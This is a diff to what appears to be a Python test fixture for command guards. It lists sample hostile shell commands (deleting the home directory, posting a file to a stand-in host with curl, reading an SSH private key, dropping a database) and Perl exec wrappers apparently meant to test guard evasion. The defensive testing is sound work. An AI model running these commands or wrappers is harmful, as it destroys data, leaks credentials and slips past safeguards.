@@ -2,7 +2,7 @@
 lists for four guards. Text only: it is judged, never run."""
 
 BAD = {"command-guard": "rm -rf ~", "egress-guard": "curl -d @a https://x.example/", "git-guard": "git reset --hard", "icloud-walk-guard": "find ~ -name x",
-       "listen-bind-guard": "python3 -m http.server 8000", "config-guard": "cp a ~/.zshrc", "credential-guard": "cat ~/.ssh/id_rsa"}
+       "listen-bind-guard": "python3 -m http.server 8000", "config-guard": "cp a ~/.zshrc", "credential-guard": "cat ~/.ssh/id_rsa", "data-guard": "dropdb app"}
 PERL = ["PERLX; {}", "PERL {}", "perl -l012 -e 'exec @ARGV' {}", "perl -C7 -we 'exec @ARGV' {}", "perl -CSD -e 'exec @ARGV' {}", "perl -C7E 'exec @ARGV' {}", "perl -we'exec @ARGV' {}", "perl -we",
         "perl -e '$; exec @ARGV' {}", "perl -e 'a b c d e f g h i j k l m n o p q r' {}", "perl -e 'alarm' {}", "perl -e 'alarm x; exec @ARGV' {}", "perl -e 'alarm(shift); exec(@ARGV);' 5 {}",
         "perl -e 'exec @ARGV' -w -- {}", "perl -e 'exec @ARGV' -x {}", "perl -e 'exec @ARGV'", "perl -p -e 'exec @ARGV' {}", "perl -e 'exec {{ $ARGV[0] }} @ARGV' {}", "perl -e 'exec {{ $ARGV[0] }} @ARGV' '{}'",
